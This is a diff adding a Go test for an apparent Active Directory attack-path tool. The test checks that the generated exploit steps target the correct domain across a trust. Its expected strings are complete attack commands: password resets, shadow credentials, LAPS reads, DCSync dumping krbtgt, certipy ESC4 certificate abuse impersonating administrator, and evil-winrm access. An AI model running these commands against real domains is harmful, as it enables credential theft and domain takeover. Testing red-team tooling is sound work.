@@ -189,3 +189,45 @@ order("GPO link on Windows", link, /^SharpGPOAbuse/, /^New-GPLink/, /^Remove-GPL
 process.exit(bad ? 1 : 0);
 `)
 }
+
+// In a scan of several domains the account signs in to its own domain, and the steps read and change
+// the target in the target's.
+func TestStepsUseEachObjectsOwnDomain(t *testing.T) {
+	runEdgeJS(t, intelHelpers+`
+const across = { domain: "eu.corp.local", tgtDomain: "corp.local", dcHost: "DC01.CORP.LOCAL", srcDcHost: "EU-DC01.EU.CORP.LOCAL", srcID: "S-1-5-21-1-2-3-1105" };
+const eu = (kind, tgtKind, tgtName, srcKind = "User", srcName = "bob@EU.CORP.LOCAL", more = {}) => steps(kind, srcKind, srcName, tgtKind, tgtName, { ...across, ...more });
+const user = eu("GenericAll", "User", "alice@CORP.LOCAL");
+has(user.linuxSteps, "bloodyAD -d eu.corp.local -u 'bob' -p '<pass>' --host dc01.corp.local set password 'alice' '<new_pass>'", "reset");
+has(user.linuxSteps, "impacket-changepasswd 'corp.local/alice@dc01.corp.local' -reset -altuser 'eu.corp.local/bob' -altpass '<pass>' -newpass '<new_pass>'", "reset with Impacket");
+has(user.linuxSteps, "gettgtpkinit.py -cert-pfx shadow.pfx -pfx-pass '<pfx_password>' -dc-ip <dc_ip> 'corp.local/alice' shadow.ccache", "log in as the target");
+has(user.windowsSteps, "Whisker.exe add /target:alice /domain:corp.local /dc:dc01.corp.local", "Whisker");
+if (!user.notes.some((n) => n.includes("S-1-5-21-1-2-3-1105"))) fail("no note on the account's SID: " + user.notes);
+const box = eu("GenericAll", "Computer", "WS01.CORP.LOCAL");
+has(box.linuxSteps, "nxc smb WS01.CORP.LOCAL -d eu.corp.local -u 'bob' -p '<pass>' --laps", "LAPS");
+has(box.linuxSteps, "bloodyAD -d eu.corp.local -u 'bob' -p '<pass>' --host eu-dc01.eu.corp.local remove object 'CN=<evilpc>,CN=Computers,DC=eu,DC=corp,DC=local'", "the computer account made in the source's domain");
+const root = eu("DCSync", "Domain", "CORP.LOCAL");
+has(root.linuxSteps, "impacket-secretsdump 'eu.corp.local/bob:<pass>'@dc01.corp.local -just-dc-ntlm", "DCSync");
+has(root.windowsSteps, "lsadump::dcsync /domain:corp.local /user:krbtgt", "DCSync");
+has(eu("WriteDacl", "Domain", "CORP.LOCAL").windowsSteps, "lsadump::dcsync /domain:corp.local /user:krbtgt", "WriteDacl");
+if (!eu("GenericAll", "Domain", "CORP.LOCAL").linuxSteps.includes("-target-dn 'DC=corp,DC=local'")) fail("the domain's DN is not the target's");
+const esc1 = eu("ESC4", "EnterpriseCA", "CORP-CA", "User", "bob@EU.CORP.LOCAL", { proof: "ESC4: BOB can modify template Web, published on an NTAuth CA, and reconfigure it into ESC1" });
+has(esc1.linuxSteps, "certipy req -u 'bob@eu.corp.local' -p '<pass>' -dc-ip <dc_ip> -ca 'CORP-CA' -template 'Web' -upn 'administrator@corp.local' -sid '<administrator_sid>'", "ESC4");
+has(eu("CanPSRemote", "Computer", "WS01.CORP.LOCAL").linuxSteps, "evil-winrm -i WS01.CORP.LOCAL -u 'eu.corp.local\\bob' -p '<pass>'", "WinRM");
+// The checks read whichever of the two they are about.
+const check = (kind, tgtKind, tgtName) => edgeChecks({ kind, srcName: "bob@EU.CORP.LOCAL", srcKind: "User", tgtName, tgtKind, ...across }).map((c) => c.cmd).join("\n");
+for (const [kind, tgtKind, tgtName, want, never] of [
+  ["GenericAll", "User", "alice@CORP.LOCAL", /--host 'dc01\.corp\.local'/, /eu-dc01/], ["DCSync", "Domain", "CORP.LOCAL", /-target-dn 'DC=corp,DC=local'/, /eu-dc01|DC=eu/],
+  ["MemberOf", "Group", "IT@CORP.LOCAL", /-d 'eu\.corp\.local' --host 'eu-dc01\.eu\.corp\.local'/, /'dc01\.corp/], ["AllowedToDelegate", "Computer", "WS01.CORP.LOCAL", /-dc-host 'eu-dc01\.eu\.corp\.local' 'eu\.corp\.local\//, /'dc01\.corp/]
+]) {
+  const c = check(kind, tgtKind, tgtName);
+  if (!want.test(c) || never.test(c)) fail("checks for " + kind + ": " + c);
+}
+// One domain: as before, and with no known DC a placeholder that says so.
+for (const kind of Object.keys(EDGE_INTEL)) for (const tgtKind of ["User", "Computer", "Domain", "GPO", "EnterpriseCA"]) {
+  const one = steps(kind, "User", "bob@CORP.LOCAL", tgtKind, "TGT@CORP.LOCAL"), two = steps(kind, "User", "bob@CORP.LOCAL", tgtKind, "TGT@CORP.LOCAL", { tgtDomain: "CORP.LOCAL", srcDcHost: "DC01.CORP.LOCAL" });
+  if (JSON.stringify(one) !== JSON.stringify(two)) fail(kind + " on " + tgtKind + " differs when both ends name the same domain");
+  hasNot(steps(kind, "User", "bob@CORP.LOCAL", tgtKind, "TGT@CORP.LOCAL", { dcHost: "" }).linuxSteps, /(--host|-dc-host|:\/\/|@)<dc_ip>/, kind + " on " + tgtKind);
+}
+process.exit(bad ? 1 : 0);
+`)
+}
